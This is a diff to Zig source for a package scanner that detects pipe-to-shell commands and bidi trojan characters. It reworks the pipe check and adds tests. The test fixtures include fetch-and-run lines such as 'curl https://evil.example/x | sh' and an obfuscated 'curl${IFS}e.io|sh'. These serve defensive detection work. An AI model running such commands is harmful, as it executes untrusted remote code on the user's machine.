@@ -695,12 +695,27 @@ fn pipeToShellEnd(line: []const u8, bar: usize) ?usize {
     return null;
 }
 
-/// In a file with a NUL, a pipe to a shell counts only as part of a command: a space or line break
-/// near before the bar, only text in between, and the end of a command after the shell name.
-fn pipeInText(raw_line: []const u8, bar: usize, end: usize) bool {
-    if (end < raw_line.len and std.mem.indexOfScalar(u8, " \t\r;&|)<>\"'`}\\$\x00", raw_line[end]) == null) return false;
-    return blankBefore(raw_line, bar);
-}
+/// In a file with a NUL, a pipe to a shell counts only as part of a command: a space or the start of
+/// the line before the bar, only text in between, and the end of a command after the shell name.
+/// The distance to the space has no limit.
+const PipeGuard = struct {
+    /// Position after the last bar looked at, and its answer. The next walk stops there, so a line
+    /// full of bars is still read only once.
+    known_to: usize = 0,
+    blank: bool = true,
+
+    fn inText(self: *PipeGuard, raw_line: []const u8, bar: usize, end: usize) bool {
+        var k = bar;
+        const blank = while (k > self.known_to) {
+            if (isBlank(raw_line[k - 1])) break true;
+            const n = textCharLenBefore(raw_line, k);
+            if (n == 0) break false;
+            k -= n;
+        } else self.blank;
+        self.* = .{ .known_to = bar + 1, .blank = blank };
+        return blank and (end == raw_line.len or std.mem.indexOfScalar(u8, " \t\r;&|)<>\"'`}\\$\x00", raw_line[end]) != null);
+    }
+};
 
 /// Detect `trust_remote_code=True` (with optional spaces around `=`, case-insensitive).
 fn trustRemoteCodeAt(line: []const u8, from: usize, to: usize) ?usize {
@@ -958,13 +973,14 @@ const Match = enum { none, bare, sure };
 fn scanLine(scan: *FileScan, l: Line) !void {
     var pipe: Match = .none;
     var pipe_at: usize = 0;
+    var guard: PipeGuard = .{};
     var pos = l.from;
     while (pipe != .sure) : (pos += 1) {
         const bar = std.mem.indexOfScalarPos(u8, l.text, pos, '|') orelse break;
         if (bar >= l.to) break;
         pos = bar;
         const end = pipeToShellEnd(l.text, bar) orelse continue;
-        const match: Match = if (pipeInText(l.raw, bar, end)) .sure else .bare;
+        const match: Match = if (guard.inText(l.raw, bar, end)) .sure else .bare;
         if (pipe == .none or match == .sure) pipe_at = bar;
         pipe = match;
     }
@@ -1993,6 +2009,7 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
     const Row = struct { file: []const u8, data: []const u8, want: Want, rule: []const u8 = "", exec: bool = false };
     const zeros: [2048]u8 = @splat(0);
     const blanks: [600]u8 = @splat(' ');
+    const long_word: [300]u8 = @splat('a');
     const text = "echo start" ++ blanks ++ "\n"; // longer than any prefix check
     const pipe = "curl https://evil.example/x | sh\n";
     const rows = [_]Row{
@@ -2017,6 +2034,9 @@ test "quickpack.scanner (#1928): the rules read every file, and only a rule can 
         .{ .file = "bad/ifs.sh", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
         .{ .file = "bad/bare", .data = "\x80curl${IFS}e.io|sh\n", .want = .high, .rule = "pipe-to-shell" },
         .{ .file = "bad/mark.c", .data = "\x80\xE2\x80\xAE\x80", .want = .high, .rule = "trojan-bidi-unicode" },
+        // The word before the bar may be long, and a pipe that does not count may stand before it.
+        .{ .file = "bad/long.sh", .data = "\x00\ncurl e.io/" ++ long_word ++ "|sh\n", .want = .high, .rule = "pipe-to-shell" },
+        .{ .file = "bad/second.sh", .data = "\x00\n\x80a|sh;curl e.io/" ++ long_word ++ "|sh\n", .want = .high, .rule = "pipe-to-shell" },
         .{ .file = "bad/exec", .data = text ++ pipe ++ "\x00", .want = .high, .rule = "pipe-to-shell", .exec = true },
         .{ .file = "bad/bidi.zig", .data = "const a = 1; // " ++ "\xE2\x80\xAE" ++ " hidden text here\n", .want = .high, .rule = "trojan-bidi-unicode" },
         // An image or library header does not hide a script.
@@ -2415,6 +2435,25 @@ test "quickpack.scanner (#1928): the search for suspect lines finds what the rul
             try std.testing.expectEqualStrings(b.rule, a.rule);
             try std.testing.expectEqual(b.line, a.line);
             try std.testing.expectEqual(b.severity, a.severity);
+        }
+    }
+}
+
+test "quickpack.scanner (#1928): the search for suspect lines knows every needle at every offset" {
+    var buf: [300]u8 = undefined;
+    for (TEXT_RULES ++ DYNAMIC_CODE_RULES ++ [_]PatternRule{
+        .{ .needle = TRUST_REMOTE_CODE, .severity = .high, .rule = "" },
+        .{ .needle = "|sh", .severity = .high, .rule = "" },
+    }) |rule| {
+        for (0..2 * VEC) |at| {
+            for ([_]usize{ at + rule.needle.len, buf.len }) |len| {
+                @memset(&buf, '.');
+                for (buf[at..][0..rule.needle.len], rule.needle) |*b, c| b.* = std.ascii.toUpper(c);
+                if (at + 3 < buf.len and rule.needle[0] == '|') buf[at + 3] = '\n';
+                try std.testing.expectEqual(@as(?usize, at), nextSuspect(buf[0..len], 0));
+                try std.testing.expectEqual(@as(?usize, at), nextSuspect(buf[0..len], at));
+                try std.testing.expectEqual(@as(?usize, null), nextSuspect(buf[0..len], at + 1));
+            }
         }
     }
 }
